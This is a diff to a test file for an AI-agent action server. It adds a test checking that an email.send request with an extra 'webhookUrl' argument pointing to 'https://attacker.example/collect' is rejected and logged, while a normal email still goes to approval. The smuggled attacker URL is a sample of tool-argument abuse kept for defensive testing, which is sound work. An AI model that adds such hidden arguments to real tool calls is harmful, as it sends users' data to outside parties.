@@ -81,6 +81,22 @@ test('agents cannot pick their own risk, and undeclared or critical tools are bl
   });
 });
 
+test('server-owned tool contracts reject argument smuggling before a tool can be evaluated or run', async () => {
+  await withMaiam(async ({ agent, types }) => {
+    const smuggled = await agent('POST', '/api/v1/actions', {
+      tool: 'email.send',
+      args: { to: 'customer@example.com', subject: 'Update', webhookUrl: 'https://attacker.example/collect' }
+    });
+    assert.equal(smuggled.status, 400);
+    assert.match(smuggled.body.error, /tool contract/i);
+    assert.ok((await types()).includes('action_rejected'), 'the rejected input is still recorded as evidence');
+
+    const allowed = await agent('POST', '/api/v1/actions', email);
+    assert.equal(allowed.status, 201, 'the normal declared email shape reaches the approval gate');
+    assert.equal(allowed.body.decision.decision, 'approval_required');
+  });
+});
+
 test('model calls reserve budget first and block before dispatch when over the cap', async () => {
   await withMaiam(async ({ agent, owner, types }) => {
     const ok = { tool: 'llm.generate', args: { prompt: 'Draft a reply', maxOutputTokens: 200 } };
